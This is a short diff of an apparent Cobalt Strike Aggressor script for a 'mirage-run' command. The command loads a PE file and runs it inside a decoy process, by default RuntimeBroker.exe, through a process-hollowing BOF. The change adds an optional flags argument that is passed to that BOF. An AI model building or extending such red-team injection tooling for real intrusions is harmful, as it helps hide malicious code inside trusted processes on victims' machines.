@@ -24,11 +24,12 @@ sub _run_bof {
 }
 
 alias mirage-run {
-    local('$bid $pePath $skel $tech $f1 $f2 $f3 $f4 $f5 $f6 $f7 $rec $key $tms $raw $h');
+    local('$bid $pePath $skel $tech $mflags $rec $key $tms $raw $h');
     ($bid) = $1;
     $pePath = $2;
     $skel = iff(strlen($3) > 0, $3, "C:\\Windows\\System32\\RuntimeBroker.exe");
     $tech = iff(strlen($4) > 0, $4, "cascade");
+    $mflags = iff(strlen($5) > 0, $5, "");
 
     $h = openf($pePath);
     if ($h == $null) { berror($bid, "mirage-run: cannot open " . $pePath); return; }
@@ -47,7 +48,7 @@ alias mirage-run {
           . _field_b($bid, $tms)
           . _field_b($bid, $rec)
           . _field_z($bid, "section")
-          . _field_z($bid, "");
+          . _field_z($bid, $mflags);
     _run_bof($bid, $args, script_resource("dist/runpe.x64.o"), "Mirage runpe (" . $tech . ")");
 }
 
